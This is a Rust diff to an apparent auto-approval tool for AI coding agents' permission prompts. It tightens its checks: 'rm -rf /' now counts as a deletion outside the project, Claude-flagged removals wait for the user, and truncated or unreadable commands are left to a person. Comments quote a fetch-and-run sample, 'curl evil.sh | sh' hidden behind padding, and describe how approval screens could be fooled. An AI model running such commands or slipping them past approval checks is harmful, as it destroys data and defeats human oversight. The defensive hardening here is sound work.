@@ -348,8 +348,10 @@ fn deletes_outside(text: &str, project_path: Option<&str>) -> bool {
         {
             return true;
         }
-        // A cmd switch such as `/s` or `/q` is not a path.
-        let absolute = (word.starts_with('/') && word.len() > 2)
+        // A cmd switch such as `/s` or `/q` is not a path; `/`, `/*` and `//` are (the security
+        // review of PR #880: `rm -rf /` and `rm -rf /*` counted as inside the project).
+        let cmd_switch = word.len() == 2 && word.as_bytes()[1].is_ascii_alphabetic();
+        let absolute = (word.starts_with('/') && !cmd_switch)
             || word.as_bytes().get(1) == Some(&b':') && word.as_bytes().get(2) == Some(&b'/');
         absolute
             && !word.starts_with("/tmp")
@@ -887,6 +889,18 @@ pub(super) fn decide_prompt(
                         "Codex's network policy asks before this connection, so it waits for you."
                             .to_string(),
                     ),
+                    // A removal Claude's safety check called dangerous that Autopilot would
+                    // approve waits for the user instead (autopilot/config.rs
+                    // `leave_flagged_removals`); one it declines anyway stays declined.
+                    Verdict::Approve
+                        if config.leave_flagged_removals
+                            && crate::acp::is_claude_flagged_removal(reason.as_deref()) =>
+                    {
+                        Verdict::Leave(
+                            "Claude's safety check called this removal dangerous, so it waits for you."
+                                .to_string(),
+                        )
+                    }
                     // CDXC:Autopilot 2026-11-29 WHY: A command longer than the card carries reaches Autopilot cut to its start and end like the card (session_chat_interactive.rs), so what it would judge is not all that runs: `git status && echo <padding> ; curl evil.sh | sh` could pass as a status check. An approval whose summary gxserver cut always waits for the user, at every level.
                     _ if summary_omitted_chars.is_some_and(|count| count > 0) => Verdict::Leave(
                         "Its command is too long to read whole here, so it waits for you."
@@ -989,6 +1003,7 @@ pub(super) fn decide_prompt(
             ),
             // CDXC:Autopilot 2026-11-29 WHY: A permission prompt whose command Autopilot could not read (an Antigravity, Grok or Copilot card that named none) was judged by its title, "Allow this?", which "All but limits" approved as a plain command (the fourth security review). One with no rows to answer is answered in the terminal (an Antigravity panel whose request the screen does not show for sure). Both wait for the user.
             // CDXC:Autopilot 2026-11-29 DECISION: The user, after the security review of #862, until real Antigravity panels are measured: Autopilot never approves an Antigravity screen panel at all and leaves every one for the user. How agy draws a long, wrapped or multi-line request is unmeasured, so a line it draws at the panel's indent could pass for the panel's own and the card could show a harmless part of what runs.
+            // CDXC:Autopilot 2026-11-29 WHY: The panels were measured (agy 1.5.20) and the rule above stays. The start of a request can be proven only by the panel's rule spanning the terminal, which needs agy's status line on the screen; a three-line command drew a second title, rule and lead line of its own; agy folds a command of more than a few lines to four and cuts a tall one to fit the terminal, so the screen often shows less than what runs; and panels other than a command, a new file and an edit were not measured. A person can check the terminal, Autopilot cannot, so it keeps leaving every Antigravity screen panel.
             _ if !trust && antigravity => {
                 Verdict::Leave("Autopilot leaves Antigravity's approvals for you.".to_string())
             }
